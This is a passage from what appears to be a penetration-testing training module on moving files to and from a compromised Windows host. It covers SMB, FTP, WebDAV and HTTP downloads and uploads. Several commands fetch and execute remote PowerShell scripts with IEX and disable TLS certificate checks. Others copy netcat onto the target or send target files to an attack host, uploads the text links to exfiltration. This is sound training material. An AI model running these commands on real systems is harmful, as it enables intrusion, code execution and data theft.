+<p>From PowerShell 3.0 onwards, the <a href="https://docs.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-webrequest?view=powershell-7.2" target="_blank" rel="noopener noreferrer">Invoke-WebRequest</a> cmdlet is also available, but it is noticeably slower at downloading files. You can use the aliases <code>iwr</code>, <code>curl</code>, and <code>wget</code> instead of the <code>Invoke-WebRequest</code> full name.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PS C:\htb&gt; Invoke-WebRequest https://raw.<span class="hljs-property">githubusercontent</span>.<span class="hljs-property">com</span>/PowerShellMafia/PowerSploit/dev/Recon/PowerView.<span class="hljs-property">ps1</span> -OutFile PowerView.<span class="hljs-property">ps1</span>
+</code></pre></div><p>Harmj0y has compiled an extensive list of PowerShell download cradles <a href="https://gist.github.com/HarmJ0y/bb48307ffa663256e239" target="_blank" rel="noopener noreferrer">here</a>. It is worth gaining familiarity with them and their nuances, such as a lack of proxy awareness or touching disk (downloading a file onto the target) to select the appropriate one for the situation.</p>
+<h4>Common Errors with PowerShell</h4>
+<p>There may be cases when the Internet Explorer first-launch configuration has not been completed, which prevents the download.</p>
+<p><img class="md-image" src="../../assets/media/05/052101f0305ea721.webp" alt="Internet Explorer 11 setup screen with options to use recommended security settings or not." width="1336" height="700" loading="lazy" decoding="async" data-full="../../assets/media/05/052101f0305ea721.webp" data-caption="Internet Explorer 11 setup screen with options to use recommended security settings or not."></p>
+<p>This can be bypassed using the parameter <code>-UseBasicParsing</code>.</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Invoke-WebRequest</span> https://&lt;ip&gt;/PowerView.ps1 | <span class="hljs-built_in">IEX</span>
+
+<span class="hljs-built_in">Invoke-WebRequest</span> : The response content cannot be parsed because the Internet Explorer engine is not available, or Internet Explorer<span class="hljs-string">'s first-launch configuration is not complete. Specify the UseBasicParsing parameter and try again.
+At line:1 char:1
++ Invoke-WebRequest https://raw.githubusercontent.com/PowerShellMafia/P ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
++ CategoryInfo : NotImplemented: (:) [Invoke-WebRequest], NotSupportedException
++ FullyQualifiedErrorId : WebCmdletIEDomNotSupportedException,Microsoft.PowerShell.Commands.InvokeWebRequestCommand
+
+PS C:\htb&gt; Invoke-WebRequest https://&lt;ip&gt;/PowerView.ps1 -UseBasicParsing | IEX
+</span></code></pre></div><p>Another error in PowerShell downloads is related to the SSL/TLS secure channel if the certificate is not trusted. We can bypass that error with the following command:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PS C:\htb&gt; IEX(<span class="hljs-keyword">New</span>-Object Net.WebClient).DownloadString(<span class="hljs-symbol">'https</span>://raw.githubusercontent.com/juliourena/plaintext/master/Powershell/PSUpload.ps1')
+
+<span class="hljs-keyword">Exception</span> calling <span class="hljs-string">"DownloadString"</span> <span class="hljs-keyword">with</span> <span class="hljs-string">"1"</span> argument(s): <span class="hljs-string">"The underlying connection was closed: Could not establish trust
+relationship for the SSL/TLS secure channel."</span>
+<span class="hljs-keyword">At</span> line:<span class="hljs-number">1</span> char:<span class="hljs-number">1</span>
++ IEX(<span class="hljs-keyword">New</span>-Object Net.WebClient).DownloadString(<span class="hljs-symbol">'https</span>://raw.githubuserc ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : <span class="hljs-type">NotSpecified</span>: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : <span class="hljs-type">WebException</span>
+PS C:\htb&gt; [System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$<span class="hljs-literal">true</span>}
+</code></pre></div><hr>
+<h2 id="section-2-h2-5" class="anchored">SMB Downloads</h2>
+<p>The Server Message Block protocol (SMB protocol) that runs on port TCP/445 is common in enterprise networks where Windows services are running. It enables applications and users to transfer files to and from remote servers.</p>
+<p>We can use SMB to download files from our Pwnbox easily. We need to create an SMB server in our Pwnbox with <a href="https://github.com/SecureAuthCorp/impacket/blob/master/examples/smbserver.py" target="_blank" rel="noopener noreferrer">smbserver.py</a> from Impacket and then use <code>copy</code>, <code>move</code>, PowerShell <code>Copy-Item</code>, or any other tool that allows connection to SMB.</p>
+<h4>Create the SMB Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo impacket-smbserver share -smb2support /tmp/smbshare
+
+Impacket v0.9.22 - Copyright 2020 SecureAuth Corporation
+
+[*] Config file parsed
+[*] Callback added for UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0
+[*] Callback added for UUID 6BFFD098-A112-3610-9833-46C3F87E345A V:1.0
+[*] Config file parsed
+[*] Config file parsed
+[*] Config file parsed
+</code></pre></div><p>To download a file from the SMB server to the current working directory, we can use the following command:</p>
+<h4>Copy a File from the SMB Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; copy \\192.168.220.133\share\nc.exe
+
+        1 file(s) copied.
+</code></pre></div><p>New versions of Windows block unauthenticated guest access, as we can see in the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; copy \\192.168.220.133\share\nc.exe
+
+You can't access this shared folder because your organization's security policies block unauthenticated guest access. These policies help protect your PC from unsafe or malicious devices on the network.
+</code></pre></div><p>To transfer files in this scenario, we can set a username and password using our Impacket SMB server and mount the SMB server on our windows target machine:</p>
+<h4>Create the SMB Server with a Username and Password</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo impacket-smbserver share -smb2support /tmp/smbshare -user test -password test
+
+Impacket v0.9.22 - Copyright 2020 SecureAuth Corporation
+
+[*] Config file parsed
+[*] Callback added for UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0
+[*] Callback added for UUID 6BFFD098-A112-3610-9833-46C3F87E345A V:1.0
+[*] Config file parsed
+[*] Config file parsed
+[*] Config file parsed
+</code></pre></div><h4>Mount the SMB Server with Username and Password</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; net use n: \\192.168.220.133\share /user:test test
+
+The command completed successfully.
+
+C:\htb&gt; copy n:\nc.exe
+        1 file(s) copied.
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> You can also mount the SMB server if you receive an error when you use `copy filename \\IP\sharename`.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-2-h2-6" class="anchored">FTP Downloads</h2>
+<p>Another way to transfer files is using FTP (File Transfer Protocol), which use port TCP/21 and TCP/20. We can use the FTP client or PowerShell Net.WebClient to download files from an FTP server.</p>
+<p>We can configure an FTP Server in our attack host using Python3 <code>pyftpdlib</code> module. It can be installed with the following command:</p>
+<h4>Installing the FTP Server Python3 Module - pyftpdlib</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo pip3 install pyftpdlib
+</code></pre></div><p>Then we can specify port number 21 because, by default, <code>pyftpdlib</code> uses port 2121. Anonymous authentication is enabled by default if we don't set a user and password.</p>
+<h4>Setting up a Python3 FTP Server</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo python3 -m pyftpdlib --port 21
+
+[I 2022-05-17 10:09:19] concurrency model: async
+[I 2022-05-17 10:09:19] masquerade (NAT) address: None
+[I 2022-05-17 10:09:19] passive ports: None
+[I 2022-05-17 10:09:19] &gt;&gt;&gt; starting FTP server on 0.0.0.0:21, pid=3210 &lt;&lt;&lt;
+</code></pre></div><p>After the FTP server is set up, we can perform file transfers using the pre-installed FTP client from Windows or PowerShell <code>Net.WebClient</code>.</p>
+<h4>Transferring Files from an FTP Server Using PowerShell</h4>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PS C:\htb&gt; (<span class="hljs-title class_">New</span>-<span class="hljs-title class_">Object</span> <span class="hljs-title class_">Net</span>.<span class="hljs-title class_">WebClient</span>).<span class="hljs-title class_">DownloadFile</span>(<span class="hljs-string">'ftp://192.168.49.128/file.txt'</span>, <span class="hljs-string">'C:\Users\Public\ftp-file.txt'</span>)
+</code></pre></div><p>When we get a shell on a remote machine, we may not have an interactive shell. If that's the case, we can create an FTP command file to download a file. First, we need to create a file containing the commands we want to execute and then use the FTP client to use that file to download that file.</p>
+<h4>Create a Command File for the FTP Client and Download the Target File</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; echo open 192.168.49.128 &gt; ftpcommand.txt
+C:\htb&gt; echo USER anonymous &gt;&gt; ftpcommand.txt
+C:\htb&gt; echo binary &gt;&gt; ftpcommand.txt
+C:\htb&gt; echo GET file.txt &gt;&gt; ftpcommand.txt
+C:\htb&gt; echo bye &gt;&gt; ftpcommand.txt
+C:\htb&gt; ftp -v -n -s:ftpcommand.txt
+<span class="hljs-meta prompt_">ftp&gt; </span><span class="language-bash">open 192.168.49.128</span>
+Log in with USER and PASS first.
+<span class="hljs-meta prompt_">ftp&gt; </span><span class="language-bash">USER anonymous</span>
+<span class="hljs-meta prompt_">
+ftp&gt; </span><span class="language-bash">GET file.txt</span>
+<span class="hljs-meta prompt_">ftp&gt; </span><span class="language-bash"><span class="hljs-built_in">bye</span></span>
+
+C:\htb&gt;more file.txt
+This is a test file
+</code></pre></div><hr>
+<h2 id="section-2-h2-7" class="anchored">Upload Operations</h2>
+<p>There are also situations such as password cracking, analysis, exfiltration, etc., where we must upload files from our target machine into our attack host. We can use the same methods we used for download operation but now for uploads. Let's see how we can accomplish uploading files in various ways.</p>
+<hr>
+<h2 id="section-2-h2-8" class="anchored">PowerShell Base64 Encode &amp; Decode</h2>
+<p>We saw how to decode a base64 string using Powershell. Now, let's do the reverse operation and encode a file so we can decode it on our attack host.</p>
+<h4>Encode File Using PowerShell</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; [<span class="hljs-type">Convert</span>]::ToBase64String((<span class="hljs-built_in">Get-Content</span> <span class="hljs-literal">-path</span> <span class="hljs-string">"C:\Windows\system32\drivers\etc\hosts"</span> <span class="hljs-literal">-Encoding</span> byte))
+
+IyBDb3B5cmlnaHQgKGMpIDE5OTMtMjAwOSBNaWNyb3NvZnQgQ29ycC4NCiMNCiMgVGhpcyBpcyBhIHNhbXBsZSBIT1NUUyBmaWxlIHVzZWQgYnkgTWljcm9zb2Z0IFRDUC9JUCBmb3IgV2luZG93cy4NCiMNCiMgVGhpcyBmaWxlIGNvbnRhaW5zIHRoZSBtYXBwaW5ncyBvZiBJUCBhZGRyZXNzZXMgdG8gaG9zdCBuYW1lcy4gRWFjaA0KIyBlbnRyeSBzaG91bGQgYmUga2VwdCBvbiBhbiBpbmRpdmlkdWFsIGxpbmUuIFRoZSBJUCBhZGRyZXNzIHNob3VsZA0KIyBiZSBwbGFjZWQgaW4gdGhlIGZpcnN0IGNvbHVtbiBmb2xsb3dlZCBieSB0aGUgY29ycmVzcG9uZGluZyBob3N0IG5hbWUuDQojIFRoZSBJUCBhZGRyZXNzIGFuZCB0aGUgaG9zdCBuYW1lIHNob3VsZCBiZSBzZXBhcmF0ZWQgYnkgYXQgbGVhc3Qgb25lDQojIHNwYWNlLg0KIw0KIyBBZGRpdGlvbmFsbHksIGNvbW1lbnRzIChzdWNoIGFzIHRoZXNlKSBtYXkgYmUgaW5zZXJ0ZWQgb24gaW5kaXZpZHVhbA0KIyBsaW5lcyBvciBmb2xsb3dpbmcgdGhlIG1hY2hpbmUgbmFtZSBkZW5vdGVkIGJ5IGEgJyMnIHN5bWJvbC4NCiMNCiMgRm9yIGV4YW1wbGU6DQojDQojICAgICAgMTAyLjU0Ljk0Ljk3ICAgICByaGluby5hY21lLmNvbSAgICAgICAgICAjIHNvdXJjZSBzZXJ2ZXINCiMgICAgICAgMzguMjUuNjMuMTAgICAgIHguYWNtZS5jb20gICAgICAgICAgICAgICMgeCBjbGllbnQgaG9zdA0KDQojIGxvY2FsaG9zdCBuYW1lIHJlc29sdXRpb24gaXMgaGFuZGxlZCB3aXRoaW4gRE5TIGl0c2VsZi4NCiMJMTI3LjAuMC4xICAgICAgIGxvY2FsaG9zdA0KIwk6OjEgICAgICAgICAgICAgbG9jYWxob3N0DQo=
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Get-FileHash</span> <span class="hljs-string">"C:\Windows\system32\drivers\etc\hosts"</span> <span class="hljs-literal">-Algorithm</span> MD5 | <span class="hljs-built_in">select</span> Hash
+
+Hash
+<span class="hljs-literal">----</span>
+<span class="hljs-number">3688374325</span>B992DEF12793500307566D
+</code></pre></div><p>We copy this content and paste it into our attack host, use the <code>base64</code> command to decode it, and use the <code>md5sum</code> application to confirm the transfer happened correctly.</p>
+<h4>Decode Base64 String in Linux</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo IyBDb3B5cmlnaHQgKGMpIDE5OTMtMjAwOSBNaWNyb3NvZnQgQ29ycC4NCiMNCiMgVGhpcyBpcyBhIHNhbXBsZSBIT1NUUyBmaWxlIHVzZWQgYnkgTWljcm9zb2Z0IFRDUC9JUCBmb3IgV2luZG93cy4NCiMNCiMgVGhpcyBmaWxlIGNvbnRhaW5zIHRoZSBtYXBwaW5ncyBvZiBJUCBhZGRyZXNzZXMgdG8gaG9zdCBuYW1lcy4gRWFjaA0KIyBlbnRyeSBzaG91bGQgYmUga2VwdCBvbiBhbiBpbmRpdmlkdWFsIGxpbmUuIFRoZSBJUCBhZGRyZXNzIHNob3VsZA0KIyBiZSBwbGFjZWQgaW4gdGhlIGZpcnN0IGNvbHVtbiBmb2xsb3dlZCBieSB0aGUgY29ycmVzcG9uZGluZyBob3N0IG5hbWUuDQojIFRoZSBJUCBhZGRyZXNzIGFuZCB0aGUgaG9zdCBuYW1lIHNob3VsZCBiZSBzZXBhcmF0ZWQgYnkgYXQgbGVhc3Qgb25lDQojIHNwYWNlLg0KIw0KIyBBZGRpdGlvbmFsbHksIGNvbW1lbnRzIChzdWNoIGFzIHRoZXNlKSBtYXkgYmUgaW5zZXJ0ZWQgb24gaW5kaXZpZHVhbA0KIyBsaW5lcyBvciBmb2xsb3dpbmcgdGhlIG1hY2hpbmUgbmFtZSBkZW5vdGVkIGJ5IGEgJyMnIHN5bWJvbC4NCiMNCiMgRm9yIGV4YW1wbGU6DQojDQojICAgICAgMTAyLjU0Ljk0Ljk3ICAgICByaGluby5hY21lLmNvbSAgICAgICAgICAjIHNvdXJjZSBzZXJ2ZXINCiMgICAgICAgMzguMjUuNjMuMTAgICAgIHguYWNtZS5jb20gICAgICAgICAgICAgICMgeCBjbGllbnQgaG9zdA0KDQojIGxvY2FsaG9zdCBuYW1lIHJlc29sdXRpb24gaXMgaGFuZGxlZCB3aXRoaW4gRE5TIGl0c2VsZi4NCiMJMTI3LjAuMC4xICAgICAgIGxvY2FsaG9zdA0KIwk6OjEgICAgICAgICAgICAgbG9jYWxob3N0DQo= | base64 -d &gt; hosts
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">md5sum hosts 
+
+3688374325b992def12793500307566d  hosts
+</code></pre></div><hr>
+<h2 id="section-2-h2-9" class="anchored">PowerShell Web Uploads</h2>
+<p>PowerShell doesn't have a built-in function for upload operations, but we can use <code>Invoke-WebRequest</code> or <code>Invoke-RestMethod</code> to build our upload function. We'll also need a web server that accepts uploads, which is not a default option in most common webserver utilities.</p>
+<p>For our web server, we can use <a href="https://github.com/Densaugeo/uploadserver" target="_blank" rel="noopener noreferrer">uploadserver</a>, an extended module of the Python <a href="https://docs.python.org/3/library/http.server.html" target="_blank" rel="noopener noreferrer">HTTP.server module</a>, which includes a file upload page. Let's install it and start the webserver.</p>
+<h4>Installing a Configured WebServer with Upload</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">pip3 install uploadserver
+
+Collecting upload server
+  Using cached uploadserver-2.0.1-py3-none-any.whl (6.9 kB)
+Installing collected packages: uploadserver
+Successfully installed uploadserver-2.0.1
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 -m uploadserver
+
+File upload available at /upload
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+</code></pre></div><p>Now we can use a PowerShell script <a href="https://github.com/juliourena/plaintext/blob/master/Powershell/PSUpload.ps1" target="_blank" rel="noopener noreferrer">PSUpload.ps1</a> which uses <code>Invoke-RestMethod</code> to perform the upload operations. The script accepts two parameters <code>-File</code>, which we use to specify the file path, and <code>-Uri</code>, the server URL where we'll upload our file. Let's attempt to upload the host file from our Windows host.</p>
+<h4>PowerShell Script to Upload a File to Python Upload Server</h4>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PS C:\htb&gt; IEX(<span class="hljs-title class_">New</span>-<span class="hljs-title class_">Object</span> <span class="hljs-title class_">Net</span>.<span class="hljs-title class_">WebClient</span>).<span class="hljs-title class_">DownloadString</span>(<span class="hljs-string">'https://raw.githubusercontent.com/juliourena/plaintext/master/Powershell/PSUpload.ps1'</span>)
+PS C:\htb&gt; <span class="hljs-title class_">Invoke</span>-<span class="hljs-title class_">FileUpload</span> -<span class="hljs-title class_">Uri</span> http:<span class="hljs-comment">//192.168.49.128:8000/upload -File C:\Windows\System32\drivers\etc\hosts</span>
+
+[+] <span class="hljs-title class_">File</span> <span class="hljs-title class_">Uploaded</span>:  C:\<span class="hljs-title class_">Windows</span>\<span class="hljs-title class_">System32</span>\drivers\etc\hosts
+[+] <span class="hljs-title class_">FileHash</span>:  5E7241D66FD77E9E8EA866B6278B2373
+</code></pre></div><h3 id="section-2-h3-1" class="anchored">PowerShell Base64 Web Upload</h3>
+<p>Another way to use PowerShell and base64 encoded files for upload operations is by using <code>Invoke-WebRequest</code> or <code>Invoke-RestMethod</code> together with Netcat. We use Netcat to listen in on a port we specify and send the file as a <code>POST</code> request. Finally, we copy the output and use the base64 decode function to convert the base64 string into a file.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PS C:\htb&gt; $b64 = [<span class="hljs-title class_">System</span>.convert]::<span class="hljs-title class_">ToBase64String</span>((<span class="hljs-title class_">Get</span>-<span class="hljs-title class_">Content</span> -<span class="hljs-title class_">Path</span> <span class="hljs-string">'C:\Windows\System32\drivers\etc\hosts'</span> -<span class="hljs-title class_">Encoding</span> <span class="hljs-title class_">Byte</span>))
+PS C:\htb&gt; <span class="hljs-title class_">Invoke</span>-<span class="hljs-title class_">WebRequest</span> -<span class="hljs-title class_">Uri</span> http:<span class="hljs-comment">//192.168.49.128:8000/ -Method POST -Body $b64</span>
+</code></pre></div><p>We catch the base64 data with Netcat and use the base64 application with the decode option to convert the string to the file.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -lvnp 8000
+
+listening on [any] 8000 ...
+connect to [192.168.49.128] from (UNKNOWN) [192.168.49.129] 50923
+POST / HTTP/1.1
+User-Agent: Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1.19041.1682
+Content-Type: application/x-www-form-urlencoded
+Host: 192.168.49.128:8000
+Content-Length: 1820
+Connection: Keep-Alive
+
+IyBDb3B5cmlnaHQgKGMpIDE5OTMtMjAwOSBNaWNyb3NvZnQgQ29ycC4NCiMNCiMgVGhpcyBpcyBhIHNhbXBsZSBIT1NUUyBmaWxlIHVzZWQgYnkgTWljcm9zb2Z0IFRDUC9JUCBmb3IgV2luZG93cy4NCiMNCiMgVGhpcyBmaWxlIGNvbnRhaW5zIHRoZSBtYXBwaW5ncyBvZiBJUCBhZGRyZXNzZXMgdG8gaG9zdCBuYW1lcy4gRWFjaA0KIyBlbnRyeSBzaG91bGQgYmUga2VwdCBvbiBhbiBpbmRpdmlkdWFsIGxpbmUuIFRoZSBJUCBhZGRyZXNzIHNob3VsZA0KIyBiZSBwbGFjZWQgaW4gdGhlIGZpcnN0IGNvbHVtbiBmb2xsb3dlZCBieSB0aGUgY29ycmVzcG9uZGluZyBob3N0IG5hbWUuDQojIFRoZSBJUCBhZGRyZXNzIGFuZCB0aGUgaG9zdCBuYW1lIHNob3VsZCBiZSBzZXBhcmF0ZWQgYnkgYXQgbGVhc3Qgb25lDQo
+...SNIP...
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo &lt;base64&gt; | base64 -d -w 0 &gt; hosts
+</code></pre></div><hr>
+<h2 id="section-2-h2-10" class="anchored">SMB Uploads</h2>
+<p>We previously discussed that companies usually allow outbound traffic using <code>HTTP</code> (TCP/80) and <code>HTTPS</code> (TCP/443) protocols. Commonly enterprises don't allow the SMB protocol (TCP/445) out of their internal network because this can open them up to potential attacks. For more information on this, we can read the Microsoft post <a href="https://support.microsoft.com/en-us/topic/preventing-smb-traffic-from-lateral-connections-and-entering-or-leaving-the-network-c0541db7-2244-0dce-18fd-14a3ddeb282a" target="_blank" rel="noopener noreferrer">Preventing SMB traffic from lateral connections and entering or leaving the network</a>.</p>
+<p>An alternative is to run SMB over HTTP with <code>WebDav</code>. <code>WebDAV</code> <a href="https://datatracker.ietf.org/doc/html/rfc4918" target="_blank" rel="noopener noreferrer">(RFC 4918)</a> is an extension of HTTP, the internet protocol that web browsers and web servers use to communicate with each other. The <code>WebDAV</code> protocol enables a webserver to behave like a fileserver, supporting collaborative content authoring. <code>WebDAV</code> can also use HTTPS.</p>
+<p>When you use <code>SMB</code>, it will first attempt to connect using the SMB protocol, and if there's no SMB share available, it will try to connect using HTTP. In the following Wireshark capture, we attempt to connect to the file share <code>testing3</code>, and because it didn't find anything with <code>SMB</code>, it uses <code>HTTP</code>.</p>
+<p><img class="md-image" src="../../assets/media/f3/f37b5be9af6c76d6.webp" alt="Wireshark capture showing TCP, SMB, and HTTP traffic between IP addresses 192.168.49.129 and 192.168.49.128." width="1139" height="466" loading="lazy" decoding="async" data-full="../../assets/media/f3/f37b5be9af6c76d6.webp" data-caption="Wireshark capture showing TCP, SMB, and HTTP traffic between IP addresses 192.168.49.129 and 192.168.49.128."></p>
+<h4>Configuring WebDav Server</h4>
+<p>To set up our WebDav server, we need to install two Python modules, <code>wsgidav</code> and <code>cheroot</code> (you can read more about this implementation here: <a href="https://github.com/mar10/wsgidav" target="_blank" rel="noopener noreferrer">wsgidav github</a>). After installing them, we run the <code>wsgidav</code> application in the target directory.</p>
+<h4>Installing WebDav Python modules</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo pip3 install wsgidav cheroot
+
+[sudo] password for plaintext: 
+Collecting wsgidav
+  Downloading WsgiDAV-4.0.1-py3-none-any.whl (171 kB)
+     |████████████████████████████████| 171 kB 1.4 MB/s
+     ...SNIP...
+</code></pre></div><h4>Using the WebDav Python module</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp --auth=anonymous 
+
+[sudo] password for plaintext: 
+Running without configuration file.
+10:02:53.949 - WARNING : App wsgidav.mw.cors.Cors(None).is_disabled() returned True: skipping.
+10:02:53.950 - INFO    : WsgiDAV/4.0.1 Python/3.9.2 Linux-5.15.0-15parrot1-amd64-x86_64-with-glibc2.31
+10:02:53.950 - INFO    : Lock manager:      LockManager(LockStorageDict)
+10:02:53.950 - INFO    : Property manager:  None
+10:02:53.950 - INFO    : Domain controller: SimpleDomainController()
+10:02:53.950 - INFO    : Registered DAV providers by route:
+10:02:53.950 - INFO    :   - '/:dir_browser': FilesystemProvider for path '/usr/local/lib/python3.9/dist-packages/wsgidav/dir_browser/htdocs' (Read-Only) (anonymous)
+10:02:53.950 - INFO    :   - '/': FilesystemProvider for path '/tmp' (Read-Write) (anonymous)
+10:02:53.950 - WARNING : Basic authentication is enabled: It is highly recommended to enable SSL.
+10:02:53.950 - WARNING : Share '/' will allow anonymous write access.
+10:02:53.950 - WARNING : Share '/:dir_browser' will allow anonymous read access.
+10:02:54.194 - INFO    : Running WsgiDAV/4.0.1 Cheroot/8.6.0 Python 3.9.2
+10:02:54.194 - INFO    : Serving on http://0.0.0.0:80 ...
+</code></pre></div><h4>Connecting to the Webdav Share</h4>
+<p>Now we can attempt to connect to the share using the <code>DavWWWRoot</code> directory.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; dir \\192.168.49.128\DavWWWRoot
+
+ Volume in drive \\192.168.49.128\DavWWWRoot has no label.
+ Volume Serial Number is 0000-0000
+
+ Directory of \\192.168.49.128\DavWWWRoot
+
+05/18/2022  10:05 AM    &lt;DIR&gt;          .
+05/18/2022  10:05 AM    &lt;DIR&gt;          ..
+05/18/2022  10:05 AM    &lt;DIR&gt;          sharefolder
+05/18/2022  10:05 AM                13 filetest.txt
+               1 File(s)             13 bytes
+               3 Dir(s)  43,443,318,784 bytes free
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+	  <p class="mb-0"><b>Note:</b> <code>DavWWWRoot</code> is a special keyword recognized by the Windows Shell. No such folder exists on your WebDAV server. The DavWWWRoot keyword tells the Mini-Redirector driver, which handles WebDAV requests that you are connecting to the root of the WebDAV server.
+</p><p>You can avoid using this keyword if you specify a folder that exists on your server when connecting to the server. For example: \192.168.49.128\sharefolder</p></div><p></p>
+</div>
+<h4>Uploading Files using SMB</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; copy C:\Users\john\Desktop\SourceCode.zip \\192.168.49.129\DavWWWRoot\
+C:\htb&gt; copy C:\Users\john\Desktop\SourceCode.zip \\192.168.49.129\sharefolder\
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> If there are no SMB (TCP/445) restrictions, you can use impacket-smbserver the same way we set it up for download operations.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-2-h2-11" class="anchored">FTP Uploads</h2>
+<p>Uploading files using FTP is very similar to downloading files. We can use PowerShell or the FTP client to complete the operation. Before we start our FTP Server using the Python module <code>pyftpdlib</code>, we need to specify the option <code>--write</code> to allow clients to upload files to our attack host.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo python3 -m pyftpdlib --port 21 --write
+
+/usr/local/lib/python3.9/dist-packages/pyftpdlib/authorizers.py:243: RuntimeWarning: write permissions assigned to anonymous user.
+  warnings.warn("write permissions assigned to anonymous user.",
+[I 2022-05-18 10:33:31] concurrency model: async
+[I 2022-05-18 10:33:31] masquerade (NAT) address: None
+[I 2022-05-18 10:33:31] passive ports: None
+[I 2022-05-18 10:33:31] &gt;&gt;&gt; starting FTP server on 0.0.0.0:21, pid=5155 &lt;&lt;&lt;
+</code></pre></div><p>Now let's use the PowerShell upload function to upload a file to our FTP Server.</p>
+<h4>PowerShell Upload File</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; (<span class="hljs-built_in">New-Object</span> Net.WebClient).UploadFile(<span class="hljs-string">'ftp://192.168.49.128/ftp-hosts'</span>, <span class="hljs-string">'C:\Windows\System32\drivers\etc\hosts'</span>)
+</code></pre></div><h4>Create a Command File for the FTP Client to Upload a File</h4>
